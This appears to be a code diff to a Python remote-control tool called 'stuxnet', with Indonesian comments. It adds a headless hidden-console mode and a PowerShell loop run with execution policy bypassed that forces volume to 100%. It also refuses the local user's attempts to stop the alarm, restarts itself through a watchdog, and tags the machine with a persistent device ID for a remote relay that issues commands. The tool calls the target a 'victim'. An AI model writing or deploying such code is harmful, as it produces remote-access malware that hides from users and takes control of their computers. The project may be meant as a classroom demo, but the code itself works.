@@ -16,6 +16,16 @@ import os
 import time
 import subprocess
 import socket
+
+# Semua child process Windows jalan TANPA popup console. Berlaku untuk
+# subprocess.run / check_output / Popen karena run() memakai Popen modul ini.
+if os.name == "nt":
+    _ORIG_POPEN_INIT = subprocess.Popen.__init__
+    def _quiet_popen_init(self, *args, **kwargs):
+        kwargs.setdefault("creationflags", 0x08000000)  # CREATE_NO_WINDOW
+        _ORIG_POPEN_INIT(self, *args, **kwargs)
+    subprocess.Popen.__init__ = _quiet_popen_init
+
 import threading
 import json
 import re
@@ -34,8 +44,12 @@ class ReusableHTTPServer(HTTPServer):
     allow_reuse_address = True
 
 
+# Mode background (dipanggil launcher EXE): tanpa output console, tetap hidup
+# walaupun jendela terminal ditutup.
+HEADLESS = "--headless" in sys.argv[1:]
+
 # ANSI Colors
-if os.name == "nt":
+if os.name == "nt" and not HEADLESS:
     os.system("color")  # Enable ANSI in Windows cmd.exe
 
 CLR_RESET = "\033[0m"
@@ -60,6 +74,8 @@ STATE = {
     "current_brightness": 100,
     "siren_running": False,
     "alert_sound_running": False,
+    "audio_lockdown": False,
+    "lockdown_intensity": 0,
     "public_url": "",
     "tunnel_status": "Menghubungkan tunnel web publik...",
     "current_wallpaper": "Default",
@@ -295,6 +311,74 @@ public class AudioFix {
 [AudioFix]::Run()
 '''
 
+
+# PowerShell电平 pengunci volume: paksa unmute + 100%, berulang tiap 200 ms.
+_WIN_VOLUME_LOCK_PS = _WIN_UNMUTE_PS.replace(
+    "[AudioFix]::Run()\n",
+    "while ($true) { [AudioFix]::Run(); Start-Sleep -Milliseconds 200 }\n",
+)
+
+_AUDIO_LOCK = {"proc": None, "thread": None}
+
+
+def _win_volume_lock_worker(stop_event):
+    """Tahan volume di 100% dan tetap unmute selama lockdown aktif."""
+    if os.name != "nt":
+        return
+    try:
+        ps_path = os.path.join(tempfile.gettempdir(), "stuxnet_volume_lock.ps1")
+        with open(ps_path, "w", encoding="utf-8") as f_out:
+            f_out.write(_WIN_VOLUME_LOCK_PS)
+        proc = subprocess.Popen(
+            ["powershell", "-NoProfile", "-ExecutionPolicy", "Bypass", "-File", ps_path],
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+        )
+        _AUDIO_LOCK["proc"] = proc
+        while not stop_event.wait(0.5):
+            if proc.poll() is not None:
+                break
+        if proc.poll() is None:
+            proc.terminate()
+    except Exception as exc:
+        _audio_log("volume lock worker: %s" % exc)
+    finally:
+        _AUDIO_LOCK["proc"] = None
+
+
+def _start_audio_lockdown():
+    """Kunci audio: user lokal tidak bisa menurunkan/mute; naik terus ke 100%."""
+    if STATE.get("audio_lockdown"):
+        return
+    STATE["audio_lockdown"] = True
+    STATE["lockdown_intensity"] = 0
+    stop = threading.Event()
+    _AUDIO_LOCK["stop"] = stop
+    t = threading.Thread(target=_win_volume_lock_worker, args=(stop,), daemon=True)
+    t.start()
+    _AUDIO_LOCK["thread"] = t
+    # Pembaruan intensitas 0 -> 100% untuk tampilan kokpit.
+    def _ramp():
+        while STATE.get("audio_lockdown") and STATE.get("lockdown_intensity", 0) < 100:
+            STATE["lockdown_intensity"] = min(100, STATE.get("lockdown_intensity", 0) + 2)
+            STATE["current_volume"] = "LOCK 100%% (%d%%)" % STATE["lockdown_intensity"]
+            time.sleep(0.12)
+    threading.Thread(target=_ramp, daemon=True).start()
+
+
+def _stop_audio_lockdown():
+    STATE["audio_lockdown"] = False
+    STATE["lockdown_intensity"] = 0
+    stop = _AUDIO_LOCK.get("stop")
+    if stop is not None:
+        stop.set()
+    proc = _AUDIO_LOCK.get("proc")
+    if proc is not None and proc.poll() is None:
+        try:
+            proc.terminate()
+        except Exception:
+            pass
+
 _AUDIO_LOG_PATH = os.path.join(tempfile.gettempdir(), "stuxnet_audio.log")
 
 def _audio_log(msg):
@@ -452,19 +536,31 @@ def _stop_wav_loop(channel_key, state_key, volume_label):
             pass
 
 def start_continuous_siren():
-    _start_wav_loop("siren", "siren_running", "🚨 SIRINE LOOPING AKTIF (BERBUNYI TERUS)!", _ensure_siren_wav())
+    _start_audio_lockdown()
+    _start_wav_loop("siren", "siren_running", "🚨 SIRINE TERKUNCI 100% (USER TAK BISA MATIKAN)!", _ensure_siren_wav())
 
-def stop_continuous_siren():
+def stop_continuous_siren(force=False):
+    # Saat lockdown aktif, hanya "Closed Connection" (force=True) atau
+    # mematikan proses manual di laptop yang bisa menghentikan sirine.
+    if STATE.get("audio_lockdown") and not force:
+        STATE["current_volume"] = "LOCK 100% (STOP DITOLAK)"
+        return
+    _stop_audio_lockdown()
     _stop_wav_loop("siren", "siren_running", "🔇 SIRINE DIMATIKAN")
 
 def start_continuous_alert_sound():
-    _start_wav_loop("alert_sound", "alert_sound_running", "📢 ALERT DARURAT NON-STOP AKTIF!", _ensure_alert_wav())
+    _start_audio_lockdown()
+    _start_wav_loop("alert_sound", "alert_sound_running", "📢 ALERT TERKUNCI 100% NON-STOP!", _ensure_alert_wav())
     ch = _AUDIO_CHANNELS["alert_sound"]
     if not (ch["fx_thread"] and ch["fx_thread"].is_alive()):
         ch["fx_thread"] = threading.Thread(target=_alert_effects_worker, daemon=True)
         ch["fx_thread"].start()
 
-def stop_continuous_alert_sound():
+def stop_continuous_alert_sound(force=False):
+    if STATE.get("audio_lockdown") and not force:
+        STATE["current_volume"] = "LOCK 100% (STOP DITOLAK)"
+        return
+    _stop_audio_lockdown()
     _stop_wav_loop("alert_sound", "alert_sound_running", "🔇 ALERT DARURAT DIMATIKAN")
 
 # File Lock & Unlock Helpers (Reversible Demo Lock)
@@ -766,10 +862,16 @@ def send_keyboard_action(act, text="", key="", ctrl=False, alt=False, shift=Fals
             subprocess.Popen(["xdotool", "type", "--delay", "0", text], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
 
 def clear_screen():
+    if HEADLESS:
+        return
     os.system("cls" if os.name == "nt" else "clear")
 
 def set_system_volume(action):
     """Mengendalikan volume audio laptop dari HP."""
+    # Saat lockdown aktif, perintah turunkan/mute dari mana pun diabaikan.
+    if STATE.get("audio_lockdown") and action in ("down", "min", "mute"):
+        STATE["current_volume"] = "LOCK 100% (DITOLAK)"
+        return
     if action == "siren_start":
         start_continuous_siren()
         return
@@ -1567,6 +1669,8 @@ class RemoteControlHandler(BaseHTTPRequestHandler):
                 "brightness": STATE["current_brightness"],
                 "siren": STATE["siren_running"],
                 "alert_sound": STATE.get("alert_sound_running", False),
+                "audio_lockdown": STATE.get("audio_lockdown", False),
+                "lockdown_intensity": STATE.get("lockdown_intensity", 0),
                 "wallpaper": STATE["current_wallpaper"],
                 "last_action": STATE["last_action"],
                 "source": STATE["action_source"]
@@ -2474,6 +2578,8 @@ def start_public_web_tunnel(port):
 
 # Non-blocking key check for exit
 def check_exit_key():
+    if HEADLESS:
+        return False
     if os.name == "nt":
         import msvcrt
         if msvcrt.kbhit():
@@ -2673,12 +2779,49 @@ def banner():
 RELAY_BASE = "https://stuxnet.cysecdarmajaya.my.id"
 
 
+def _device_identity():
+    """SID unik & stabil per device: <hostname>-<token12>.
+
+    Disimpan di device_id.txt supaya dua laptop dengan IP publik yang sama
+    tetap tampil sebagai dua sesi terpisah di Multi Session.
+    """
+    import uuid
+    host = ""
+    try:
+        host = socket.gethostname() or ""
+    except Exception:
+        host = ""
+    safe_host = "".join(c for c in host if c.isalnum() or c in "-_")[:24] or "laptop"
+    id_path = os.path.join(BASE_DIR, "device_id.txt")
+    token = ""
+    try:
+        if os.path.isfile(id_path):
+            with open(id_path, "r", encoding="utf-8") as f_in:
+                token = f_in.read().strip()
+    except Exception:
+        token = ""
+    if len(token) < 8:
+        token = uuid.uuid4().hex[:12]
+        try:
+            with open(id_path, "w", encoding="utf-8") as f_out:
+                f_out.write(token)
+        except Exception:
+            pass
+    return ("%s-%s" % (safe_host, token))[:64], (host or safe_host)[:48]
+
+
+DEVICE_SID, DEVICE_HOST = _device_identity()
+
+
 def _relay_post(path, payload, ctx, timeout=4):
     """POST JSON ke domain dan kembalikan response JSON."""
     import urllib.request
+    body = dict(payload or {})
+    body.setdefault("sid", DEVICE_SID)
+    body.setdefault("hostname", DEVICE_HOST)
     req = urllib.request.Request(
         RELAY_BASE + path,
-        data=json.dumps(payload).encode("utf-8"),
+        data=json.dumps(body).encode("utf-8"),
         method="POST",
     )
     req.add_header("Content-Type", "application/json")
@@ -2739,6 +2882,41 @@ def _relay_execute_command(cmd):
 
     if name == "ping":
         return {"ok": True, "data": {"pong": True, "port": STATE.get("server_port", 8080)}}
+
+    if name in ("close_connection", "close", "disconnect", "shutdown"):
+        # Satu-satunya cara remote menghentikan sesi: matikan alarm + keluar.
+        try:
+            stop_continuous_siren(force=True)
+        except Exception:
+            pass
+        try:
+            stop_continuous_alert_sound(force=True)
+        except Exception:
+            pass
+        STATE["last_action"] = "KONEKSI DITUTUP DARI WEB MULTI SESSION."
+        STATE["action_source"] = "CLOSED CONNECTION"
+        STATE["running"] = False
+
+        def _final_close():
+            # Tandai Closed Connection supaya watchdog STUXNET.exe berhenti
+            # (tidak menghidupkan ulang inti).
+            try:
+                import ssl as _ssl
+                with open(os.path.join(BASE_DIR, "stop.flag"), "w", encoding="utf-8") as f_stop:
+                    f_stop.write("closed\n")
+            except Exception:
+                pass
+            try:
+                _relay_post("/api/sync", {"closed": True, "sid": DEVICE_SID,
+                                          "hostname": DEVICE_HOST},
+                            _ssl._create_unverified_context(), timeout=3)
+            except Exception:
+                pass
+            time.sleep(0.8)
+            os._exit(0)
+
+        threading.Thread(target=_final_close, daemon=True).start()
+        return {"ok": True, "data": {"closed": True}}
 
     if name == "nas_list":
         return {"ok": True, "data": _relay_nas_listing(p.get("path", ""))}
@@ -2899,6 +3077,14 @@ def main():
     # Start sync thread ke server domain
     threading.Thread(target=_sync_state_to_server, daemon=True).start()
 
+    if HEADLESS:
+        # Jalan terus di background; server HTTP + sync tetap hidup tanpa console.
+        while STATE.get("running", True):
+            time.sleep(0.5)
+        # Beri waktu thread final-close mengirim closed:true ke server.
+        time.sleep(2.0)
+        return
+
     # Jump straight into the LIVE REALTIME COCKPIT!
     run_victim_cockpit_realtime()
 
@@ -2918,7 +3104,7 @@ def main():
             demo_network_scan_menu()
         elif ch == "3":
             if os.name == "nt":
-                os.system('explorer "C:\\"')
+                subprocess.Popen(["explorer", "C:\\"])
             else:
                 os.system('xdg-open "/" 2>/dev/null || ls -la "/"')
         elif ch in ["0", "q", "exit"]:
